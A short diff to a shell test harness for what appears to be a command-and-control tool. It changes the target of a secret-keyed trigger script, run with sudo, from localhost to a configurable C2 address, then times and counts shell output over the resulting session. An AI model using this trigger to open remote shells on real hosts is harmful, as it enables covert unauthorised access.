@@ -32,7 +32,7 @@ leg() {  # $1=server secret  $2=tag
     done
     sleep 2
     sudo -n env TRIGGER_SECRET="$SECRET" \
-        python3 "$TOOL/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+        python3 "$TOOL/scripts/trigger.py" "${C2_IP:-127.0.0.1}" >/dev/null 2>&1
     sleep 30
     sudo -n pkill -f c2_session.py 2>/dev/null
     sleep 6   # module trigger cooldown between legs
@@ -133,7 +133,7 @@ leg_large() {
         --auto-cmd 'seq 1 4000' --timeout 40 >"$TMP/large.out" 2>"$TMP/large.err" &
     sleep 1
     sudo -n env TRIGGER_SECRET="$SECRET" \
-        python3 "$TOOL/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+        python3 "$TOOL/scripts/trigger.py" "${C2_IP:-127.0.0.1}" >/dev/null 2>&1
     sleep 40
     sudo -n pkill -f c2_session.py 2>/dev/null
     # The shell prompt follows the output on the same pty: count the
